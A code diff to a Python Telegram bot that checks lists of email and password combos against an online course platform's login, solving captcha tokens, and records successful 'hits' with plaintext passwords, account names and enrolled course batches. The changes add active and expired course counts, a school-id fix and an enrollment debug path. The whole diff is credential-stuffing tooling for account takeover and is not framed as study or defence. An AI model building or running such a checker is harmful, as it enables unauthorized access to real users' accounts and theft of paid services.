@@ -1,4 +1,5 @@
 import os, asyncio, logging, io, time, uuid, threading, re, html as _html
+from urllib.parse import urlparse
 from concurrent.futures import ThreadPoolExecutor
 from dotenv import load_dotenv
 from telegram import Update
@@ -32,6 +33,11 @@ def authorized(update: Update) -> bool:
         log.warning("UNAUTHORIZED id=%s username=@%s",
                     update.effective_user.id, update.effective_user.username)
     return ok
+
+
+def _origin_of(url: str) -> str:
+    p = urlparse(url)
+    return f"{p.scheme}://{p.netloc}"
 
 
 _SITE_CACHE = {}
@@ -106,7 +112,6 @@ def set_user_site(context, url: str, school_id: str = None,
         return None, "empty url"
     cfg = discover_cached(url)
     if cfg.get("error"):
-        # if any manual override given, allow constructing config anyway
         if not (school_id or site_key):
             return None, cfg["error"]
         cfg = {"url": _normalize_url(url), "school_id": school_id,
@@ -127,7 +132,6 @@ def set_user_site(context, url: str, school_id: str = None,
         cfg["site_key"] = lc.SITE_KEY
         cfg["action"] = cfg.get("action") or lc.SITE_ACTION
     context.user_data["site"] = cfg
-    # refresh cache with any override so subsequent lookups see it
     if cfg.get("school_id"):
         _SITE_CACHE[_normalize_url(url).lower()] = cfg
     return cfg, None
@@ -152,20 +156,35 @@ def check_one(email, password, site):
     if err:
         log.warning("CAPTCHA_ERR %s: %s", email, err)
         return {"email": email, "password": password, "status": "captcha_err", "reason": err}
-    origin = site["url"].rstrip("/")
+
+    origin = _origin_of(site["url"])
     referer = site["url"]
+
     res = lc.do_login(email, password, site["school_id"], rtoken, str(uuid.uuid4()),
                       None, 30, False, origin, referer)
     if not res["ok"]:
         log.warning("LOGIN_FAIL %s: %s", email, res["reason"])
         return {"email": email, "password": password, "status": "failed", "reason": res["reason"]}
+
     token = res["token"]
-    courses_detailed = lc.do_enrolled_courses_detailed(token, site["school_id"], None, 30, False,
-                                                       origin, referer)
+    info = res["info"] or {}
+    login_school = str(info.get("schoolId") or site["school_id"])
+
+    courses_detailed = lc.do_enrolled_courses_detailed(
+        token, login_school, None, 30, False, origin, referer)
+
     if not courses_detailed:
-        return {"email": email, "password": password, "status": "no_courses"}
+        return {"email": email, "password": password, "status": "no_courses",
+                "token": token, "login_school": login_school,
+                "site_school": site["school_id"]}
+
+    active = [c for c in courses_detailed if not c.get("expired")]
+    expired = [c for c in courses_detailed if c.get("expired")]
+
     return {"email": email, "password": password, "status": "hit", "token": token,
-            "name": (res["info"] or {}).get("name", ""), "courses": courses_detailed}
+            "name": info.get("name", ""), "courses": courses_detailed,
+            "active_count": len(active), "expired_count": len(expired),
+            "login_school": login_school}
 
 
 # ── telegram handlers ─────────────────────────────────────────────────────
@@ -270,7 +289,6 @@ async def cmd_diagnose(update, context):
 
 
 async def cmd_test(update, context):
-    """Run one combo through check_one and reply with full result + reason."""
     if not authorized(update):
         return await update.message.reply_text("🔒 not authorized")
     site = get_user_site(context)
@@ -296,18 +314,50 @@ async def cmd_test(update, context):
         return await msg.edit_text(f"❌ exception: {repr(e)[:300]}")
 
     status = result.get("status")
-    lines = [f"🧪 <b>test result</b>", "", f"email: <code>{_html.escape(email)}</code>"]
-    lines.append(f"status: <code>{status}</code>")
+    lines = ["🧪 <b>test result</b>", "", f"email: <code>{_html.escape(email)}</code>",
+             f"status: <code>{status}</code>"]
     if result.get("reason"):
         lines.append(f"reason: <code>{_html.escape(str(result['reason'])[:500])}</code>")
     if status == "hit":
         lines.append(f"name: <code>{_html.escape(result.get('name', ''))}</code>")
-        lines.append(f"batches: {len(result.get('courses', []))}")
+        lines.append(f"batches: {len(result.get('courses', []))} "
+                     f"(active {result.get('active_count', 0)} · "
+                     f"expired {result.get('expired_count', 0)})")
         for c in result.get("courses", []):
-            lines.append(f"  • {_html.escape(c.get('title', '?'))} (exp {c.get('expiry') or 'N/A'})")
+            tag = " [EXPIRED]" if c.get("expired") else ""
+            lines.append(f"  • {_html.escape(c.get('title', '?'))}{tag} "
+                         f"(exp {c.get('expiry') or 'N/A'})")
+    if status == "no_courses":
+        lines.append(f"login_school: <code>{result.get('login_school')}</code> · "
+                     f"site_school: <code>{result.get('site_school')}</code>")
+        token = result.get("token")
+        if token:
+            try:
+                dbg = await asyncio.to_thread(
+                    lc.enrolled_debug, token,
+                    result.get("login_school") or site["school_id"],
+                    None, 30, False, _origin_of(site["url"]), site["url"])
+                lines.append("")
+                lines.append("🔬 <b>enrollment debug</b>")
+                lines.append(f"field: <code>{_html.escape(str(dbg.get('field')))}</code>")
+                if dbg.get("err"):
+                    lines.append(f"err: <code>{_html.escape(str(dbg['err'])[:300])}</code>")
+                if dbg.get("note"):
+                    lines.append(f"note: <code>{_html.escape(str(dbg['note']))}</code>")
+                lines.append(f"enroll nodes: {len(dbg.get('nodes') or [])}")
+                if dbg.get("nodes"):
+                    first = dbg["nodes"][0]
+                    lines.append("first node keys: " + ", ".join(first.keys()))
+                lines.append(f"product_ids: {dbg.get('product_ids')}")
+                if dbg.get("products_err"):
+                    lines.append(f"products_err: <code>{_html.escape(str(dbg['products_err'])[:300])}</code>")
+                lines.append(f"products: {len(dbg.get('products') or [])}")
+            except Exception as e:
+                lines.append(f"debug failed: {repr(e)[:200]}")
     lines.append("")
     lines.append(f"🌐 <code>{_html.escape(site['url'])}</code> · school <code>{site['school_id']}</code>")
-    lines.append(f"🔑 key <code>{_html.escape(site['site_key'][:30])}...</code> · action <code>{_html.escape(site['action'])}</code>")
+    lines.append(f"🔑 key <code>{_html.escape(site['site_key'][:30])}...</code> · "
+                 f"action <code>{_html.escape(site['action'])}</code>")
     await msg.edit_text("\n".join(lines), parse_mode=ParseMode.HTML)
 
 
@@ -355,7 +405,7 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
 
     results, lock = [], threading.Lock()
     state = {"done": 0, "hit": 0, "bad": 0, "err": 0}
-    bad_reasons = []  # keep unique reasons for the summary
+    bad_reasons = []
 
     def work(email, password):
         if context.user_data.get("stop"):
@@ -372,7 +422,7 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             if st == "hit": state["hit"] += 1
             elif st in ("failed", "no_courses"):
                 state["bad"] += 1
-                if st == "failed" and r.get("reason"):
+                if r.get("reason"):
                     bad_reasons.append(r["reason"])
             else: state["err"] += 1
         return r
@@ -408,18 +458,25 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
     hits = [r for r in results if r["status"] == "hit"]
     errs = [r for r in results if r["status"] == "captcha_err"]
 
+    total_active = sum(r.get("active_count", 0) for r in hits)
+    total_expired = sum(r.get("expired_count", 0) for r in hits)
+    extra = ""
+    if hits:
+        extra = f"\n📚 active batches: {total_active} · expired: {total_expired}"
+
     tail = ""
     if bad_reasons:
-        # show top reason for bad logins
         from collections import Counter
         top, cnt = Counter(bad_reasons).most_common(1)[0]
         tail += f"\n\n<i>top login-fail: {_html.escape(str(top)[:140])}</i>"
     if errs:
         tail += f"\n<i>last captcha err: {_html.escape(errs[-1]['reason'][:120])}</i>"
+
     await context.bot.edit_message_text(
         chat_id=chat_id, message_id=status.message_id,
         text=(f"✅ done · {len(results)} checked\n"
-              f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}" + tail),
+              f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}"
+              f"{extra}" + tail),
         parse_mode=ParseMode.HTML)
 
     avail_bytes = None
@@ -442,10 +499,13 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             det.append(f"Password  : {r.get('password', '')}")
             if r.get("name"):
                 det.append(f"Name      : {r['name']}")
-            det.append(f"Batches   : {len(r['courses'])}")
+            det.append(f"Batches   : {len(r['courses'])} "
+                       f"(active {r.get('active_count', 0)} · "
+                       f"expired {r.get('expired_count', 0)})")
             det.append("")
             for c in r["courses"]:
-                det.append(f"  ▸ {c.get('title', 'Unknown Batch')}")
+                tag = "  [EXPIRED]" if c.get("expired") else ""
+                det.append(f"  ▸ {c.get('title', 'Unknown Batch')}{tag}")
                 det.append(f"      Expires: {c.get('expiry') or 'N/A'}")
             det.append("")
         det.append("=" * 64)
